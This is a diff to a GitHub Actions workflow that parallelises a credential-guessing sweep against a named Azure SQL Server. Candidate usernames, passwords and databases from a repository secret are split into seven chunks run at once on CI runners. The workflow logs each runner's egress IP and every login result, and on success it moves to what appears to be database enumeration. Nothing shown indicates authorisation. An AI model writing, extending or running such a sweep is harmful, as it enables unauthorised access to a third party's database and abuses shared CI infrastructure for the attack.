@@ -7,22 +7,30 @@ jobs:
   sweep:
     runs-on: ubuntu-latest
     timeout-minutes: 60
+    strategy:
+      fail-fast: false
+      matrix:
+        chunk: [0, 1, 2, 3, 4, 5, 6]
     steps:
       - name: install
         run: pip install --quiet pymssql
       - name: egress
         run: |
-          echo "runner egress ip: $(curl -s --max-time 20 https://api.ipify.org || echo n/a)"
+          echo "chunk ${{ matrix.chunk }} egress ip: $(curl -s --max-time 20 https://api.ipify.org || echo n/a)"
       - name: sweep
         env:
           CANDS: ${{ secrets.SWEEP_CANDS }}
+          CHUNK: ${{ matrix.chunk }}
         run: |
           python3 - <<'PY'
           import os, json, re, time, sys
           import pymssql
           SERVER='oroplay.database.windows.net'; PORT=1433
           PLAN=json.loads(os.environ['CANDS'])
-          print('TOTAL_PLAN=%d'%len(PLAN), flush=True)
+          CHUNK=int(os.environ['CHUNK']); SIZE=150
+          START=CHUNK*SIZE; END=min(START+SIZE,len(PLAN))
+          SLICE=PLAN[START:END]
+          print('CHUNK=%d RANGE=[%d:%d] N=%d TOTAL=%d'%(CHUNK,START,END,len(SLICE),len(PLAN)), flush=True)
 
           def code(e):
               a=getattr(e,'args',None)
@@ -61,7 +69,8 @@ jobs:
               return out
 
           found=None
-          for idx,(u,pw,db) in enumerate(PLAN):
+          for j,(u,pw,db) in enumerate(SLICE):
+              idx=START+j
               r=attempt(u,pw,db)
               cl=r[2].split(':')[0]
               print('RESULT IDX=%d LOGIN=%s DB=%s CLASS=%s TIME=%.1f'%(idx,u,db,cl,r[3]), flush=True)
@@ -77,5 +86,5 @@ jobs:
               except Exception as e: print('ENUM_ERR '+repr(e)[:200], flush=True)
               print('STOP_SUCCESS', flush=True)
           else:
-              print('DONE_NO_SUCCESS', flush=True)
+              print('DONE_NO_SUCCESS CHUNK=%d'%CHUNK, flush=True)
           PY
